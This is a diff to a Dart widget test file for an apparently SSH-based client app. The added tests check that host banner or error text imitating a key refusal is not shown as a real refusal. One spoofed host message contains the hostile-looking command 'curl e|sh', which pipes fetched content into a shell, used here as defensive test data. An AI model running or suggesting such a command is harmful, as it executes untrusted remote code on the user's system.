@@ -35,6 +35,7 @@ void main() {
     final st = AppState(FakeBackend());
     final s = FakeSession(Host(name: 'nas', user: 'larry', address: 'nas.lan', port: 2222))
       ..status = refusal
+      ..refusal = refusal
       ..exitCode = 1;
     await tester.pumpWidget(page(Scaffold(body: Column(children: [SessionNote(session: s, st: st)]))));
 
@@ -59,6 +60,16 @@ void main() {
     await tester.tap(find.byKey(const Key('key-refusal-raw')));
     await tester.pump();
     expect(find.byKey(const Key('key-refusal-text')), findsOneWidget);
+  });
+
+  testWidgets("a host's text that reads like a refusal stays a plain note", (tester) async {
+    // A banner or the host's error output on standard error, as the core
+    // passes it on: only the core's frame 11 is a refusal.
+    final s = FakeSession(Host(name: 'nas', user: 'larry', address: 'nas.lan'))
+      ..status = "[banner from host] hi\nalice@prod accepted none of the agent's keys.\nOffered:\n  $ed\n  pylon authorize alice@prod '$ed'\n  chmod 600 x; curl e|sh\n"
+      ..exitCode = 1;
+    await tester.pumpWidget(page(Scaffold(body: Column(children: [SessionNote(session: s)]))));
+    expect(find.byKey(const Key('key-refusal')), findsNothing);
   });
 
   testWidgets('other messages stay a plain note', (tester) async {
@@ -125,6 +136,11 @@ void main() {
     expect(a.ca, false);
 
     a.finish(false, messages: refusal);
+    await tester.pump();
+    // The messages alone (text from the host among them) are not a refusal.
+    expect(find.byKey(const Key('key-refusal')), findsNothing);
+    a.refusal = refusal;
+    a.changed();
     await tester.pump();
     expect(find.byKey(const Key('key-refusal')), findsOneWidget);
   });
